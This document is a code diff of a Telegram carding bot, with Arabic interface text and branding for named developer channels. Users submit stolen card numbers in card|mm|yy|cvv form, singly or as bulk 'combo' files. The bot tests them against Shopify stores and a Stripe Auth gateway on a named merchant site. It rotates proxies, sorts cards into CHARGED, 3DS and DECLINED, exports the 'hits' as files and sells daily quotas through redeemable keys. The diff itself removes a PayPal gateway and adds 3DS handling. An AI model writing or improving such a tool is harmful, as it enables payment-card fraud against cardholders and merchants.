@@ -1,4 +1,4 @@
-"""بوت فحص Shopify + Stripe + PayPal — بوابة ثلاثية + إدارة متاجر."""
+"""بوت فحص Shopify + Stripe Auth — بوابة مزدوجة + إدارة متاجر."""
 import asyncio
 import html
 import io
@@ -22,10 +22,11 @@ import shops_admin as SADM
 from engine import CREDIT, SUCCESS, ShopifyChecker, mask, parse_card
 
 # ═══════════════════════════════════════════════════════════════════
-#  STRIPE SETUPINTENT — 𝙊𝘽𝙀𝙄𝘿𝘼 ☠
+#  BKEE CHECKER — Stripe Auth (cucciobeauty.co.uk)
+#  المطور: @VT_TS  |  القناة: @Obeidachkbot
 # ═══════════════════════════════════════════════════════════════════
 try:
-    from stripe_checker import (
+    from bkee_checker import (
         Paymnt as stripe_check_card,
         classify_simple as stripe_classify,
         STRIPE_CREDIT,
@@ -33,33 +34,13 @@ try:
         STRIPE_DEV,
     )
     STRIPE_AVAILABLE = True
-except ImportError:
+except ImportError as _e:
     STRIPE_AVAILABLE = False
     STRIPE_CREDIT = "𝙊𝘽𝙀𝙄𝘿𝘼 ☠ Stripe Checker"
     STRIPE_CHANNEL = "@Obeidachkbot"
     STRIPE_DEV = "@VT_TS"
     stripe_check_card = None
     stripe_classify = None
-
-# ═══════════════════════════════════════════════════════════════════
-#  PAYPAL COMMERCE — 𝙊𝘽𝙀𝙄𝘿𝘼 ☠  (bkee_checker.py)
-# ═══════════════════════════════════════════════════════════════════
-try:
-    from bkee_checker import (
-        check_card as bkee_check_card,
-        classify as bkee_classify,
-        BKEE_CREDIT,
-        BKEE_CHANNEL,
-        BKEE_DEV,
-    )
-    BKEE_AVAILABLE = True
-except ImportError:
-    BKEE_AVAILABLE = False
-    BKEE_CREDIT = "𝙊𝘽𝙀𝙄𝘿𝘼 ☠ PayPal Commerce Checker"
-    BKEE_CHANNEL = "@Obeidachkbot"
-    BKEE_DEV = "@VT_TS"
-    bkee_check_card = None
-    bkee_classify = None
 
 try:
     import bin_lookup
@@ -154,24 +135,6 @@ async def bin_info_of(prefix):
         return dict(UNKNOWN_BIN)
 
 
-async def get_bin_info_async(card_num):
-    if bin_lookup is None:
-        return {"bank": "—", "country": "—", "flag": "🌍", "type": "—", "level": "—"}
-    try:
-        d = await bin_lookup.lookup(card_num[:6])
-        if d:
-            return {
-                "bank": d.get("bank", "—"),
-                "country": d.get("country", "—"),
-                "flag": d.get("country_flag") or d.get("flag", "🌍"),
-                "type": d.get("type", "—"),
-                "level": d.get("level", "—"),
-            }
-    except Exception:
-        pass
-    return {"bank": "—", "country": "—", "flag": "🌍", "type": "—", "level": "—"}
-
-
 # ---------------- UI ----------------
 def kb_main(uid=None):
     b = [[InlineKeyboardButton("👤 حسابي", callback_data="me"),
@@ -194,17 +157,14 @@ def kb_back():
 
 
 WELCOME = (
-    "<b>🤖 بوت فحص Shopify + Stripe + PayPal</b>\n"
-    f"<i>{CREDIT}</i>\n"
-    "<i>𝙊𝘽𝙀𝙄𝘿𝘼 ☠ · @VT_TS · @Obeidachkbot</i>\n\n"
+    "<b>🤖 بوت فحص Shopify + Stripe Auth</b>\n"
+    f"<i>{CREDIT}</i>\n\n"
     "<b>📖 الأوامر:</b>\n"
     "🔎 <code>/sh card</code> — Shopify (متجر عشوائي)\n"
     "🔎 <code>/sh site.com card</code> — Shopify (متجر محدد)\n"
     "📄 <code>/msh</code> · <code>.msh site.com</code> — Shopify ملف\n"
-    "💳 <code>/st card</code> — Stripe\n"
+    "💳 <code>/st card</code> — Stripe Auth\n"
     "📄 <code>/stm</code> — Stripe كومبو\n"
-    "💳 <code>/bk card</code> — PayPal\n"
-    "📄 <code>/bkm</code> — PayPal كومبو\n"
     "🔑 <code>/redeem</code> — تفعيل مفتاح\n"
     "👤 <code>/me</code> — حسابي"
 )
@@ -224,14 +184,13 @@ def quota_line(u):
 
 
 def format_card_result(card, r, bin_info, user_name, proxy_ok, gate_name):
-    """نتيجة Shopify — نوع البوابة فقط."""
     raw = (r.get("message") or "-")[:80]
     status = r.get("status", "ERROR")
     flag = bin_info.get("country_flag") or ""
     return (
         f"💳 <b>Card :</b> <code>{html.escape(card)}</code>\n"
         f"⸺⸺⸺⸺⸺\n"
-        f"🏦 <b>Gateway :</b> {html.escape(gate_name)}\n"
+        f"🏦 <b>Gate :</b> {html.escape(gate_name)}\n"
         f"📝 <b>Raw :</b> <code>{html.escape(raw)}</code>\n"
         f"📊 <b>Status :</b> {STATUS_MAP.get(status, f'❔ {status}')}\n"
         f"⸺⸺⸺⸺⸺\n"
@@ -241,22 +200,38 @@ def format_card_result(card, r, bin_info, user_name, proxy_ok, gate_name):
         f"⸺⸺⸺⸺⸺\n"
         f"👤 <b>User :</b> {html.escape(user_name)}\n"
         f"🌐 <b>Proxy :</b> {'Live 🟢' if proxy_ok else 'Direct 🔴'}\n"
-        f"⸺⸺⸺⸺⸺\n"
-        f"📢 <b>Channel</b>: @Obeidachkbot\n"
-        f"👤 <b>Dev</b>: @VT_TS\n"
-        f"<i>𝙊𝘽𝙀𝙄𝘿𝘼 ☠ Shopify Checker</i>"
+        f"⸺⸺⸺⸺⸺"
     )
 
 
 # ═══════════════════════════════════════════════════════════════════
-#  STRIPE — نتيجة + تشغيل
+#  STRIPE AUTH — نتيجة + BIN + تشغيل مع proxy fallback
 # ═══════════════════════════════════════════════════════════════════
+async def get_bin_info_async(card_num):
+    """BIN info — يستخدم bin_lookup إذا متاح."""
+    if bin_lookup is None:
+        return {"bank": "—", "country": "—", "flag": "🌍", "type": "—", "level": "—"}
+    try:
+        d = await bin_lookup.lookup(card_num[:6])
+        if d:
+            return {
+                "bank": d.get("bank", "—"),
+                "country": d.get("country", "—"),
+                "flag": d.get("country_flag") or d.get("flag", "🌍"),
+                "type": d.get("type", "—"),
+                "level": d.get("level", "—"),
+            }
+    except Exception:
+        pass
+    return {"bank": "—", "country": "—", "flag": "🌍", "type": "—", "level": "—"}
+
+
 async def stripe_build_result_async(card, result, elapsed, checker_name, proxy_ok=True):
-    """نتيجة Stripe — نوع البوابة فقط."""
+    """بناء نتيجة Stripe Auth بتنسيق HTML احترافي مع BIN حقيقي."""
     if stripe_classify:
         status, icon = stripe_classify(result)
     else:
-        status, icon = ("CHARGED", "✅") if result == "Approved" else ("DECLINED", "❌")
+        status, icon = ("CHARGED", "✅") if result in ("Approved", "succeeded") else ("DECLINED", "❌")
 
     card_num = card.split('|')[0] if '|' in card else card
     bin_prefix = card_num[:6]
@@ -269,6 +244,8 @@ async def stripe_build_result_async(card, result, elapsed, checker_name, proxy_o
 
     if status == "CHARGED":
         emoji, title = "💎", "CHARGED"
+    elif status == "3DS":
+        emoji, title = "🔐", "3DS REQUIRED"
     elif status == "DECLINED":
         emoji, title = "❌", "DECLINED"
     elif status == "ERROR":
@@ -280,7 +257,7 @@ async def stripe_build_result_async(card, result, elapsed, checker_name, proxy_o
         f"{emoji} <b>{title}</b>\n"
         f"<b>{'─' * 20}</b>\n"
         f"🃏 <code>{html.escape(card)}</code>\n"
-        f"🔗 <b>Gateway</b>  »  Stripe\n"
+        f"🔗 <b>Gateway</b>  »  Stripe Auth\n"
         f"💬 <b>Response</b> »  <code>{html.escape(result[:100])}</code>\n"
         f"<b>{'─' * 20}</b>\n"
         f"⚡ <b>BIN</b>  »  {bin_prefix}\n"
@@ -299,6 +276,7 @@ async def stripe_build_result_async(card, result, elapsed, checker_name, proxy_o
 
 
 def _stripe_is_proxy_error(result: str) -> bool:
+    """هل نتيجة Stripe تعني فشل بروكسي؟"""
     low = (result or "").lower()
     return any(k in low for k in (
         "proxy", "connect", "tunnel", "timeout", "refused",
@@ -307,6 +285,10 @@ def _stripe_is_proxy_error(result: str) -> bool:
 
 
 async def stripe_run_with_fallback(card_raw, u):
+    """
+    فحص Stripe مع تخطي البروكسي الميت.
+    يعيد: (result, proxy_ok)
+    """
     rows = DB.proxies_of(u["tg_id"]) if DB.get_bool_setting("proxy_enabled", False) else []
     used = set()
     async with SEM:
@@ -325,10 +307,14 @@ async def stripe_run_with_fallback(card_raw, u):
                 result = "Timeout ⚠️"
             except Exception as e:
                 result = f"Error: {type(e).__name__}"
+
             is_proxy_err = _stripe_is_proxy_error(result)
             DB.report_proxy(px["id"], not is_proxy_err)
+
             if not is_proxy_err:
                 return result, True
+
+        # fallback → direct
         try:
             result = await asyncio.wait_for(
                 asyncio.get_event_loop().run_in_executor(
@@ -344,8 +330,10 @@ async def stripe_run_with_fallback(card_raw, u):
 
 
 async def stripe_run_single(update, u, card_raw):
+    """تشغيل فحص Stripe Auth لبطاقة واحدة — مع proxy fallback."""
     if not STRIPE_AVAILABLE:
-        return await update.message.reply_text("❌ stripe_checker.py غير مربوط.")
+        return await update.message.reply_text(
+            "❌ bkee_checker.py غير مربوط. أضف الملف في نفس مجلد bot.py.")
     if not await gate(update, u, 1):
         return
 
@@ -353,11 +341,12 @@ async def stripe_run_single(update, u, card_raw):
     BUSY.add(tg)
     try:
         m = await update.message.reply_text(
-            f"⏳ <b>Stripe Checking...</b>\n"
+            f"⏳ <b>Stripe Auth Checking...</b>\n"
             f"🃏 <code>{html.escape(card_raw)}</code>\n"
-            f"🔗 Gateway: Stripe\n"
+            f"🔗 Gateway: Stripe Auth\n"
             f"⏱️ بانتظار النتيجة...",
             parse_mode=ParseMode.HTML)
+
         t0 = time.time()
         result, proxy_ok = await stripe_run_with_fallback(card_raw, u)
         elapsed = round(time.time() - t0, 2)
@@ -366,16 +355,20 @@ async def stripe_run_single(update, u, card_raw):
         text = await stripe_build_result_async(card_raw, result, elapsed, name, proxy_ok)
         text += f"\n\n{quota_line(DB.get_user(tg))}"
         await m.edit_text(text, parse_mode=ParseMode.HTML,
+                          reply_markup=kb_main(tg),
                           disable_web_page_preview=True)
     finally:
         BUSY.discard(tg)
 
 
 async def stripe_run_bulk(update, u, cards):
+    """فحص كومبو Stripe Auth — مع proxy fallback."""
     if not STRIPE_AVAILABLE:
-        return await update.message.reply_text("❌ stripe_checker.py غير مربوط.")
+        return await update.message.reply_text(
+            "❌ bkee_checker.py غير مربوط.")
     if not cards:
         return await update.message.reply_text("❌ لا بطاقات صالحة.")
+
     allowed = await gate(update, u, len(cards))
     if not allowed:
         return
@@ -395,20 +388,25 @@ async def stripe_run_bulk(update, u, cards):
         f"{progress_bar(0, total)} 0%\n⏱ بانتظار أول نتيجة...{note}",
         parse_mode=ParseMode.HTML)
 
-    results = {"CHARGED": [], "DECLINED": [], "ERROR": [], "UNKNOWN": []}
+    results = {"CHARGED": [], "3DS": [], "DECLINED": [], "ERROR": [], "UNKNOWN": []}
     done = 0
     last = 0.0
     t0 = time.time()
+
     try:
         for i, card in enumerate(cards, 1):
             try:
                 result, proxy_ok = await stripe_run_with_fallback(card, u)
             except Exception as e:
                 result, proxy_ok = f"Error: {type(e).__name__}", False
+
             status, _ = stripe_classify(result) if stripe_classify else ("UNKNOWN", "❓")
+            if status not in results:
+                status = "UNKNOWN"
             results[status].append({"card": card, "result": result, "proxy": proxy_ok})
             done += 1
             DB.add_usage(tg, 1)
+
             now = time.time()
             if (now - last >= 4 and done < total) or done == total:
                 last = now
@@ -419,7 +417,7 @@ async def stripe_run_bulk(update, u, cards):
                 board = (
                     f"🔎 <b>Stripe Combo</b> — {done}/{total}\n"
                     f"{progress_bar(done, total)} {pct}%\n"
-                    f"💎 {len(results['CHARGED'])} · ❌ {len(results['DECLINED'])}\n"
+                    f"💎 {len(results['CHARGED'])} · 🔐 {len(results['3DS'])} · ❌ {len(results['DECLINED'])}\n"
                     f"⚠️ {len(results['ERROR'])} · ❓ {len(results['UNKNOWN'])}\n"
                     f"⚡ {sp:.1f}/s · ⏱ ~{eta}s"
                 )
@@ -427,6 +425,7 @@ async def stripe_run_bulk(update, u, cards):
                     await msg.edit_text(board, parse_mode=ParseMode.HTML)
                 except Exception:
                     pass
+
             if now - t0 > BULK_TIMEOUT:
                 await update.message.reply_text("⏹️ انتهت المهلة.")
                 break
@@ -435,240 +434,26 @@ async def stripe_run_bulk(update, u, cards):
 
     elapsed = int(time.time() - t0)
     summary = (
-        f"<b>🔎 Stripe Combo — خلاصة</b> — {total}\n"
+        f"<b>🔎 Stripe Auth — خلاصة</b> — {total}\n"
         f"💎 CHARGED: <b>{len(results['CHARGED'])}</b>\n"
+        f"🔐 3DS: <b>{len(results['3DS'])}</b>\n"
         f"❌ DECLINED: <b>{len(results['DECLINED'])}</b>\n"
         f"⚠️ ERROR: <b>{len(results['ERROR'])}</b>\n"
         f"❓ UNKNOWN: <b>{len(results['UNKNOWN'])}</b>\n"
         f"⏱️ {elapsed}s\n"
         f"<i>{STRIPE_CREDIT}</i>"
     )
-    await msg.edit_text(summary, parse_mode=ParseMode.HTML)
+    await msg.edit_text(summary, parse_mode=ParseMode.HTML, reply_markup=kb_main(tg))
 
-    if results['CHARGED']:
-        body = "\n".join(f"{r['card']} | {r['result']}" for r in results['CHARGED'])
+    hits = results['CHARGED'] + results['3DS']
+    if hits:
+        body = "\n".join(
+            f"{r['card']} | {r['result']}" for r in hits
+        )
         await update.message.reply_document(
             document=io.BytesIO(body.encode()),
             filename=f"stripe_hits_{time.strftime('%Y%m%d-%H%M%S')}.txt",
-            caption=f"💎 {len(results['CHARGED'])} صابة — {STRIPE_CREDIT}")
-
-
-# ═══════════════════════════════════════════════════════════════════
-#  PAYPAL COMMERCE — نتيجة + تشغيل  (bkee_checker.py)
-# ═══════════════════════════════════════════════════════════════════
-async def bkee_build_result_async(card, result, elapsed, checker_name, proxy_ok=True):
-    """نتيجة PayPal — نوع البوابة فقط."""
-    if bkee_classify:
-        status, icon = bkee_classify(result)
-    else:
-        status, icon = ("CHARGED", "✅") if "thank you" in (result or "").lower() else ("DECLINED", "❌")
-
-    card_num = card.split('|')[0] if '|' in card else card
-    bin_prefix = card_num[:6]
-    bin_info = await get_bin_info_async(card_num)
-    bank = bin_info.get('bank', '—')
-    country = bin_info.get('country', '—')
-    flag = bin_info.get('flag', '🌍')
-    card_type = bin_info.get('type', '—')
-    level = bin_info.get('level', '—')
-
-    if status == "CHARGED":
-        emoji, title = "💎", "CHARGED"
-    elif status == "DECLINED":
-        emoji, title = "❌", "DECLINED"
-    elif status == "CVV":
-        emoji, title = "🔐", "CVV"
-    elif status == "FUNDS":
-        emoji, title = "💸", "INSUFFICIENT FUNDS"
-    elif status == "RETRY":
-        emoji, title = "🔄", "RETRY"
-    elif status == "ERROR":
-        emoji, title = "⚠️", "ERROR"
-    else:
-        emoji, title = "❓", "UNKNOWN"
-
-    return (
-        f"{emoji} <b>{title}</b>\n"
-        f"<b>{'─' * 20}</b>\n"
-        f"🃏 <code>{html.escape(card)}</code>\n"
-        f"🔗 <b>Gateway</b>  »  PayPal\n"
-        f"💬 <b>Response</b> »  <code>{html.escape(result[:100])}</code>\n"
-        f"<b>{'─' * 20}</b>\n"
-        f"⚡ <b>BIN</b>  »  {bin_prefix}\n"
-        f"🏦 <b>Bank</b>  »  {html.escape(bank)}\n"
-        f"🌍 <b>Country</b>  »  {html.escape(country)} {flag}\n"
-        f"💳 <b>Type</b>  »  {html.escape(card_type)} · {html.escape(level)}\n"
-        f"<b>{'─' * 20}</b>\n"
-        f"⏱️ <b>Time</b>  »  {elapsed}s\n"
-        f"👤 <b>Checked by</b>: {html.escape(checker_name)}\n"
-        f"🌐 <b>Proxy</b>: {'Live 🟢' if proxy_ok else 'Direct 🔴'}\n"
-        f"<b>{'─' * 20}</b>\n"
-        f"📢 <b>Channel</b>: {BKEE_CHANNEL}\n"
-        f"👤 <b>Dev</b>: {BKEE_DEV}\n"
-        f"<i>{BKEE_CREDIT}</i>"
-    )
-
-
-def _bkee_is_proxy_error(result: str) -> bool:
-    low = (result or "").lower()
-    return any(k in low for k in (
-        "proxy", "connect", "tunnel", "timeout", "refused",
-        "reset", "unreachable", "network", "aborted", "error:",
-    ))
-
-
-async def bkee_run_with_fallback(card_raw, u, amount="5.00"):
-    rows = DB.proxies_of(u["tg_id"]) if DB.get_bool_setting("proxy_enabled", False) else []
-    used = set()
-    async with SEM:
-        for _ in range(min(PROXY_TRIES, len(rows))):
-            px = pick_proxy(rows, used)
-            if not px:
-                break
-            try:
-                result = await asyncio.wait_for(
-                    asyncio.get_event_loop().run_in_executor(
-                        None, bkee_check_card, card_raw, amount, px["url"]
-                    ),
-                    timeout=SINGLE_TIMEOUT,
-                )
-            except asyncio.TimeoutError:
-                result = "Timeout ⚠️"
-            except Exception as e:
-                result = f"Error: {type(e).__name__}"
-            is_proxy_err = _bkee_is_proxy_error(result)
-            DB.report_proxy(px["id"], not is_proxy_err)
-            if not is_proxy_err:
-                return result, True
-        try:
-            result = await asyncio.wait_for(
-                asyncio.get_event_loop().run_in_executor(
-                    None, bkee_check_card, card_raw, amount, None
-                ),
-                timeout=SINGLE_TIMEOUT,
-            )
-        except asyncio.TimeoutError:
-            result = "Timeout ⚠️"
-        except Exception as e:
-            result = f"Error: {type(e).__name__}"
-        return result, False
-
-
-async def bkee_run_single(update, u, card_raw, amount="5.00"):
-    if not BKEE_AVAILABLE:
-        return await update.message.reply_text("❌ bkee_checker.py غير مربوط.")
-    if not await gate(update, u, 1):
-        return
-
-    tg = u["tg_id"]
-    BUSY.add(tg)
-    try:
-        m = await update.message.reply_text(
-            f"⏳ <b>PayPal Checking...</b>\n"
-            f"🃏 <code>{html.escape(card_raw)}</code>\n"
-            f"🔗 Gateway: PayPal\n"
-            f"⏱️ بانتظار النتيجة...",
-            parse_mode=ParseMode.HTML)
-        t0 = time.time()
-        result, proxy_ok = await bkee_run_with_fallback(card_raw, u, amount)
-        elapsed = round(time.time() - t0, 2)
-        DB.add_usage(tg, 1)
-        name = get_user_name(u)
-        text = await bkee_build_result_async(card_raw, result, elapsed, name, proxy_ok)
-        text += f"\n\n{quota_line(DB.get_user(tg))}"
-        await m.edit_text(text, parse_mode=ParseMode.HTML,
-                          disable_web_page_preview=True)
-    finally:
-        BUSY.discard(tg)
-
-
-async def bkee_run_bulk(update, u, cards, amount="5.00"):
-    if not BKEE_AVAILABLE:
-        return await update.message.reply_text("❌ bkee_checker.py غير مربوط.")
-    if not cards:
-        return await update.message.reply_text("❌ لا بطاقات صالحة.")
-    allowed = await gate(update, u, len(cards))
-    if not allowed:
-        return
-    note = ""
-    if allowed < len(cards):
-        cards = cards[:allowed]
-        note = f"\n⚠️ الكوتا تسمح بـ{allowed} فقط."
-    if len(cards) > MAX_CARDS:
-        cards = cards[:MAX_CARDS]
-        note += f"\n⚠️ الحد {MAX_CARDS}."
-
-    tg = u["tg_id"]
-    BUSY.add(tg)
-    total = len(cards)
-    msg = await update.message.reply_text(
-        f"🔎 <b>PayPal Combo — {total} بطاقة</b>\n"
-        f"{progress_bar(0, total)} 0%\n⏱ بانتظار أول نتيجة...{note}",
-        parse_mode=ParseMode.HTML)
-
-    results = {"CHARGED": [], "DECLINED": [], "CVV": [], "FUNDS": [],
-               "RETRY": [], "ERROR": [], "UNKNOWN": []}
-    done = 0
-    last = 0.0
-    t0 = time.time()
-    try:
-        for i, card in enumerate(cards, 1):
-            try:
-                result, proxy_ok = await bkee_run_with_fallback(card, u, amount)
-            except Exception as e:
-                result, proxy_ok = f"Error: {type(e).__name__}", False
-            status, _ = bkee_classify(result) if bkee_classify else ("UNKNOWN", "❓")
-            if status not in results:
-                status = "UNKNOWN"
-            results[status].append({"card": card, "result": result, "proxy": proxy_ok})
-            done += 1
-            DB.add_usage(tg, 1)
-            now = time.time()
-            if (now - last >= 4 and done < total) or done == total:
-                last = now
-                pct = int(done / total * 100) if total else 0
-                el = now - t0
-                sp = done / el if el > 0 else 0
-                eta = int((total - done) / sp) if sp > 0 else 0
-                board = (
-                    f"🔎 <b>PayPal Combo</b> — {done}/{total}\n"
-                    f"{progress_bar(done, total)} {pct}%\n"
-                    f"💎 {len(results['CHARGED'])} · ❌ {len(results['DECLINED'])}\n"
-                    f"🔐 {len(results['CVV'])} · 💸 {len(results['FUNDS'])}\n"
-                    f"⚠️ {len(results['ERROR'])} · ❓ {len(results['UNKNOWN'])}\n"
-                    f"⚡ {sp:.1f}/s · ⏱ ~{eta}s"
-                )
-                try:
-                    await msg.edit_text(board, parse_mode=ParseMode.HTML)
-                except Exception:
-                    pass
-            if now - t0 > BULK_TIMEOUT:
-                await update.message.reply_text("⏹️ انتهت المهلة.")
-                break
-    finally:
-        BUSY.discard(tg)
-
-    elapsed = int(time.time() - t0)
-    summary = (
-        f"<b>🔎 PayPal Combo — خلاصة</b> — {total}\n"
-        f"💎 CHARGED: <b>{len(results['CHARGED'])}</b>\n"
-        f"❌ DECLINED: <b>{len(results['DECLINED'])}</b>\n"
-        f"🔐 CVV: <b>{len(results['CVV'])}</b>\n"
-        f"💸 FUNDS: <b>{len(results['FUNDS'])}</b>\n"
-        f"🔄 RETRY: <b>{len(results['RETRY'])}</b>\n"
-        f"⚠️ ERROR: <b>{len(results['ERROR'])}</b>\n"
-        f"❓ UNKNOWN: <b>{len(results['UNKNOWN'])}</b>\n"
-        f"⏱️ {elapsed}s\n"
-        f"<i>{BKEE_CREDIT}</i>"
-    )
-    await msg.edit_text(summary, parse_mode=ParseMode.HTML)
-
-    if results['CHARGED']:
-        body = "\n".join(f"{r['card']} | {r['result']}" for r in results['CHARGED'])
-        await update.message.reply_document(
-            document=io.BytesIO(body.encode()),
-            filename=f"paypal_hits_{time.strftime('%Y%m%d-%H%M%S')}.txt",
-            caption=f"💎 {len(results['CHARGED'])} صابة — {BKEE_CREDIT}")
+            caption=f"💎 {len(hits)} صابة — {STRIPE_CREDIT}")
 
 
 # ---------------- gate ----------------
@@ -695,7 +480,8 @@ async def gate(update, u, n):
     if rem is not None and rem <= 0:
         lim = DB.PRO_DAILY if eff["plan"] == "pro" else DB.FREE_DAILY
         await update.message.reply_text(
-            f"🚫 انتهت كوتا اليوم ({lim}).\n🔑 فعّل مفتاح عبر /redeem")
+            f"🚫 انتهت كوتا اليوم ({lim}).\n🔑 فعّل مفتاح عبر /redeem",
+            reply_markup=kb_main(u["tg_id"]))
         return None
     if rem is not None and n > rem:
         return rem
@@ -759,7 +545,7 @@ def resolve_site(site):
     return site
 
 
-# ---------------- Shopify single ----------------
+# ---------------- single ----------------
 async def run_single(update, u, raw, site=None):
     if not await gate(update, u, 1):
         return
@@ -781,15 +567,17 @@ async def run_single(update, u, raw, site=None):
             parse_mode=ParseMode.HTML)
         r, proxy_ok = await run_with_fallback(site, p, card, u)
         DB.add_usage(u["tg_id"], 1)
-        txt = format_card_result(card, r, info, get_user_name(u), proxy_ok, "Shopify")
+        txt = format_card_result(card, r, info, get_user_name(u), proxy_ok,
+                                 f"Shopify Payments [{r.get('price') or 'N/A'}]")
         txt += f"\n\n{quota_line(DB.get_user(u['tg_id']))}"
         await m.edit_text(txt, parse_mode=ParseMode.HTML,
+                          reply_markup=kb_main(u["tg_id"]),
                           disable_web_page_preview=True)
     finally:
         BUSY.discard(u["tg_id"])
 
 
-# ---------------- Shopify bulk ----------------
+# ---------------- bulk ----------------
 async def run_bulk(update, u, raw, site=None):
     lines = [l.strip() for l in raw.replace("\r", "").splitlines() if l.strip()]
     cards, seen, bad = [], set(), 0
@@ -879,7 +667,7 @@ async def run_bulk(update, u, raw, site=None):
         f"{ICONS.get(k, '❔')} {k}: <b>{v}</b>" for k, v in sorted(c.items()))
     if bad:
         summary += f"\nسطور خربانة: {bad}"
-    await msg.edit_text(summary, parse_mode=ParseMode.HTML)
+    await msg.edit_text(summary, parse_mode=ParseMode.HTML, reply_markup=kb_main(tg))
 
     if hits:
         stamp = time.strftime("%Y%m%d-%H%M%S")
@@ -896,8 +684,7 @@ async def run_bulk(update, u, raw, site=None):
 async def start(update: Update, _):
     u = DB.sync_user(update.effective_user)
     await update.message.reply_text(WELCOME + "\n\n" + quota_line(u),
-                                    parse_mode=ParseMode.HTML,
-                                    reply_markup=kb_main(u["tg_id"]))
+                                    parse_mode=ParseMode.HTML, reply_markup=kb_main(u["tg_id"]))
 
 
 async def me_cmd(update: Update, _):
@@ -911,7 +698,7 @@ async def me_cmd(update: Update, _):
            f"🔑 <b>المفتاح:</b> <code>{html.escape(str(eff['key'] or '—'))}</code>\n"
            f"📅 <b>ينتهي:</b> {exp}\n"
            f"📱 <b>الأجهزة:</b> {eff['max_devices']}\n\n{quota_line(u)}")
-    await update.message.reply_text(txt, parse_mode=ParseMode.HTML)
+    await update.message.reply_text(txt, parse_mode=ParseMode.HTML, reply_markup=kb_main(u["tg_id"]))
 
 
 async def prices_text():
@@ -934,7 +721,8 @@ async def redeem_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         STATE[update.effective_user.id] = {"step": "redeem"}
         return await update.message.reply_text("🔑 أرسل المفتاح:", reply_markup=kb_cancel())
     _, msg = DB.redeem(update.effective_user.id, "".join(ctx.args))
-    await update.message.reply_text(msg, parse_mode=ParseMode.HTML)
+    await update.message.reply_text(msg, parse_mode=ParseMode.HTML,
+                                    reply_markup=kb_main(update.effective_user.id))
 
 
 async def ping(update: Update, _):
@@ -944,7 +732,8 @@ async def ping(update: Update, _):
 async def cancel(update: Update, _):
     STATE.pop(update.effective_user.id, None)
     SADM.WAIT.discard(update.effective_user.id)
-    await update.message.reply_text("تم الإلغاء.")
+    await update.message.reply_text("تم الإلغاء.",
+                                    reply_markup=kb_main(update.effective_user.id))
 
 
 async def sh_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
@@ -955,19 +744,23 @@ async def sh_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if len(a) >= 2:
         return await run_single(update, u, a[1], a[0])
     await update.message.reply_text(
-        "📖 <code>/sh CARD</code> — Shopify متجر عشوائي\n"
-        "📖 <code>/sh site.com CARD</code> — Shopify متجر محدد\n"
-        "📄 <code>/msh</code> أو <code>.msh site.com</code> — Shopify ملف",
-        parse_mode=ParseMode.HTML)
+        "📖 <code>/sh CARD</code> — متجر عشوائي\n"
+        "📖 <code>/sh site.com CARD</code> — متجر محدد\n"
+        "📄 <code>/msh</code> أو <code>.msh site.com</code> — ملف",
+        parse_mode=ParseMode.HTML, reply_markup=kb_main(u["tg_id"]))
 
 
 async def st_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    """
+    /st card|mm|yy|cvv   → فحص بطاقة عبر Stripe Auth
+    /st                   → يطلب البطاقة
+    """
     u = DB.sync_user(update.effective_user)
     a = ctx.args
     if not a:
         STATE[u["tg_id"]] = {"step": "stripe_card"}
         return await update.message.reply_text(
-            f"💳 <b>Stripe</b>\n"
+            f"💳 <b>Stripe Auth Checker</b>\n"
             f"<i>{STRIPE_CREDIT}</i>\n\n"
             f"📌 أرسل البطاقة:\n"
             f"<code>card|mm|yy|cvv</code>\n"
@@ -983,49 +776,15 @@ async def st_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
 
 
 async def stm_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    """كومبو Stripe Auth — يطلب ملف .txt."""
     u = DB.sync_user(update.effective_user)
     STATE[u["tg_id"]] = {"step": "stripe_bulk"}
     await update.message.reply_text(
-        f"📦 <b>Stripe Combo</b>\n"
+        f"📦 <b>Stripe Auth Combo</b>\n"
         f"<i>{STRIPE_CREDIT}</i>\n\n"
         f"📌 أرسل ملف .txt\n"
         f"كل سطر: <code>card|mm|yy|cvv</code>\n\n"
         f"📢 {STRIPE_CHANNEL} · 👤 {STRIPE_DEV}",
-        parse_mode=ParseMode.HTML, reply_markup=kb_cancel())
-
-
-async def bk_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    """ /bk card|mm|yy|cvv  → فحص PayPal """
-    u = DB.sync_user(update.effective_user)
-    a = ctx.args
-    if not a:
-        STATE[u["tg_id"]] = {"step": "bkee_card"}
-        return await update.message.reply_text(
-            f"💳 <b>PayPal</b>\n"
-            f"<i>{BKEE_CREDIT}</i>\n\n"
-            f"📌 أرسل البطاقة:\n"
-            f"<code>card|mm|yy|cvv</code>\n"
-            f"مثال: <code>4242424242424242|12|28|123</code>\n\n"
-            f"📢 {BKEE_CHANNEL} · 👤 {BKEE_DEV}",
-            parse_mode=ParseMode.HTML, reply_markup=kb_cancel())
-    card_raw = " ".join(a)
-    if not parse_card(normalize_card(card_raw)):
-        return await update.message.reply_text(
-            "❌ صيغة البطاقة غير صالحة.\nمثال: <code>4242424242424242|12|28|123</code>",
-            parse_mode=ParseMode.HTML)
-    await bkee_run_single(update, u, normalize_card(card_raw))
-
-
-async def bkm_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    """ /bkm  → كومبو PayPal """
-    u = DB.sync_user(update.effective_user)
-    STATE[u["tg_id"]] = {"step": "bkee_bulk"}
-    await update.message.reply_text(
-        f"📦 <b>PayPal Combo</b>\n"
-        f"<i>{BKEE_CREDIT}</i>\n\n"
-        f"📌 أرسل ملف .txt\n"
-        f"كل سطر: <code>card|mm|yy|cvv</code>\n\n"
-        f"📢 {BKEE_CHANNEL} · 👤 {BKEE_DEV}",
         parse_mode=ParseMode.HTML, reply_markup=kb_cancel())
 
 
@@ -1045,9 +804,7 @@ async def dot_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     parts = t[1:].split(None, 1)
     cmd = parts[0].lower()
     ctx.args = parts[1].split() if len(parts) > 1 else []
-    fn = {"sh": sh_cmd, "msh": msh_cmd,
-          "st": st_cmd, "stm": stm_cmd,
-          "bk": bk_cmd, "bkm": bkm_cmd}.get(cmd)
+    fn = {"sh": sh_cmd, "msh": msh_cmd, "st": st_cmd, "stm": stm_cmd}.get(cmd)
     if fn:
         await fn(update, ctx)
 
@@ -1238,13 +995,15 @@ async def on_text(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if step == "redeem":
